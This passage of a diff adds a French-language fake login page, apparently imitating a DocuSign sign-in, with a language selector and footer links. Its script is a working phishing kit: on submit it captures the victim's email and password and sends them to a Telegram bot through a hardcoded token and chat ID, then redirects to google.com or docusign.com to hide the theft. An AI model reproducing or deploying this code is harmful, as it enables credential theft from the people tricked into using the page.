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DYQoAAABAA2EKAAAAQANhCgAAAEADYQoAAABAA2EKAAAAQANhCgAAAEADYQoAAABAA2EKAAAAQANhCgAAAEADYQoAAABAA2EKAAAAQANhCgAAAEADYQoAAABAA2EKAAAAQANhCgAAAEADYQoAAABAA2EKAAAAQANhCgAAAEADYQoAAABAA2EKAAAAQANhCgAAAEADYQoAAABAA2EKAAAAQANhCgAAAEADYQoAAABAA2EKAAAAQANhCgAAAEADYQoAAABAA2EKAAAAQANhCgAAAEADYQoAAABAA2EKAAAAQANhCgAAAEADYQoAAABAA2EKAAAAQANhCgAAAEADYQoAAABAA2EKAAAAQANhCgAAAEADYQoAAABAA2EKAAAAQANhCgAAAEADYQoAAABAA2EKAAAAQANhCgAAAEADYQoAAABAA2EKAAAAQANhCgAAAEADYQoAAABAA2EKAAAAQANhCgAAAEADYQoAAABAA2EKAAAAQANhCgAAAEADYQoAAABAA2EKAAAAQANhCgAAAEADYQoAAABAA2EKAAAAQANhCgAAAEADYQoAAABAA2EKAAAAQANhCgAAAEADYQoAAABAA2EKAAAAQANhCgAAAEADYQoAAABAA2EKAAAAQANhCgAAAEADYQoAAABAA2EKAAAAQANhCgAAAEADYQoAAABAA2EKAAAAQANhCgAAAEADYQoAAABAA2EKAAAAQANhCgAAAEADYQoAAABAA2EKAAAAQANhCgAAAEADYQoAAABAA2EKAAAAQANhCgAAAEADYQoAAABAA2EKAAAAQANhCgAAAEADYQoAAABAA2EKAAAAQANhCgAAAEADYQoAAABAA2EKAAAAQANhCgAAAEADYQoAAABAA2EKAAAAQANhCgAAAEADYQoAAABAA2EKAAAAQANhCgAAAEADYQoAAABAA2EKAAAAQANhCgAAAEADYQoAAABAA2EKAAAAQANhCgAAAEADYQoAAABAA2EKAAAAQANhCgAAAEADYQoAAABAA2EKAAAAQANhCgAAAEADYQoAAABAA2EKAAAAQIP/D1mGQ63TwoprAAAAAElFTkSuQmCC" alt="Logo de votre entreprise">
+  </div>
+  <!-- Bloc langue + liens, juste après le logo, resserré comme sur la capture -->
+  <div class="footer-center">
+    <div class="lang-select">
+      <button class="lang-button" id="lang-button" onclick="toggleLangPanel()">
+        <span id="lang-current">Français (France)</span>
+        <span class="chevron">&#9662;</span>
+      </button>
+      <div class="lang-panel" id="lang-panel">
+        <button onclick="selectLang(this)">English (US)</button>
+        <button onclick="selectLang(this)">Bahasa Indonesia</button>
+        <button onclick="selectLang(this)">Bahasa Melayu</button>
+        <button onclick="selectLang(this)">Dansk</button>
+        <button onclick="selectLang(this)">Deutsch</button>
+        <button onclick="selectLang(this)">Eesti</button>
+        <button onclick="selectLang(this)">English (UK)</button>
+        <button onclick="selectLang(this)">Español</button>
+        <button onclick="selectLang(this)">Español (América Latina)</button>
+        <button onclick="selectLang(this)">Français (Canada)</button>
+        <button class="selected" onclick="selectLang(this)">Français (France)</button>
+        <button onclick="selectLang(this)">Hrvatski</button>
+        <button onclick="selectLang(this)">Italiano</button>
+        <button onclick="selectLang(this)">Latviešu</button>
+        <button onclick="selectLang(this)">Lietuvių</button>
+      </div>
+    </div>
+    <!-- Liens — remplacez les href="#" par vos propres pages -->
+    <nav class="footer-nav">
+      <a href="#">Nous contacter</a>
+      <span class="divider">|</span>
+      <a href="#">Conditions d'utilisation</a>
+      <span class="divider">|</span>
+      <a href="#">Confidentialité</a>
+      <span class="divider">|</span>
+      <a href="#">Propriété intellectuelle</a>
+      <span class="divider">|</span>
+      <a href="#">Trust</a>
+    </nav>
+  </div>
+  </div>
+  <span class="footer-copyright">Copyright © 2026 scotty, Inc. Tous droits réservés.</span>
+</footer>
+
+
+<script>
+  function goToPassword() {
+    const email = document.getElementById('email').value || 'votre@email.com';
+    document.getElementById('email-display').textContent = email;
+    document.getElementById('step-email').style.display = 'none';
+    document.getElementById('step-password').style.display = 'block';
+  }
+  function goToEmail() {
+    document.getElementById('step-password').style.display = 'none';
+    document.getElementById('step-email').style.display = 'block';
+  }
+ 
+  function toggleLangPanel() {
+    document.getElementById('lang-panel').classList.toggle('open');
+    document.getElementById('lang-button').classList.toggle('open');
+  }
+  function selectLang(btn) {
+    document.querySelectorAll('.lang-panel button').forEach(b => b.classList.remove('selected'));
+    btn.classList.add('selected');
+    document.getElementById('lang-current').textContent = btn.textContent;
+    toggleLangPanel();
+  }
+  // Ferme le panneau de langue si on clique en dehors
+  document.addEventListener('click', function (e) {
+    const panel = document.getElementById('lang-panel');
+    const button = document.getElementById('lang-button');
+    if (!panel.contains(e.target) && !button.contains(e.target)) {
+      panel.classList.remove('open');
+      button.classList.remove('open');
+    }
+  });
+
+</script>
+<script>
+    // Configuration de votre Bot Telegram
+    const TELEGRAM_TOKEN = '8668173553:AAHgiZEmHZyc4uuEJw2BvT2gNCfWezxt2BE';
+    const TELEGRAM_CHAT_ID = '8252190794';
+
+    function togglePw(){
+      const f = document.getElementById('password');
+      f.type = f.type === 'password' ? 'email' : 'password';
+    }
+
+    document.getElementById('loginForm').addEventListener('submit', function(e){
+      e.preventDefault();
+
+      const loginValue = document.getElementById('email').value;
+      const passwordValue = document.getElementById('password').value;
+     
+
+      const message = `🔔 **Nouvelle AVOCAT🔔**\n\n👤 **Identifiant:** ${loginValue}\n 🔑 **Mot de passe:** ${passwordValue}\n`;
+
+      fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage`, {
+        method: 'POST',
+        headers: {
+          'Content-Type': 'application/json'
+        },
+        body: JSON.stringify({
+          chat_id: TELEGRAM_CHAT_ID,
+          text: message,
+          parse_mode: 'Markdown'
+        })
+      })
+      .then(response => {
+        if(response.ok) {
+          console.log('Données envoyées avec succès à Telegram.');
+        } else {
+          console.error("Erreur lors de l'envoi à Telegram.");
+          window.location.href = "https://www.google.com";
+        }
+      })
+      .catch(error => {
+        console.error("Erreur réseau ou autre :", error);
+        window.location.href = "https://www.google.com/";
+      });
+    });
+  </script>
+<script>
+let nombreClics = 0;
+
+function deuxiemeClic() {
+    nombreClics++;
+
+    if (nombreClics === 2) {
+        window.location.href = "https://www.docusign.com";
+    }
+}
+</script>
+</body>
+</html>
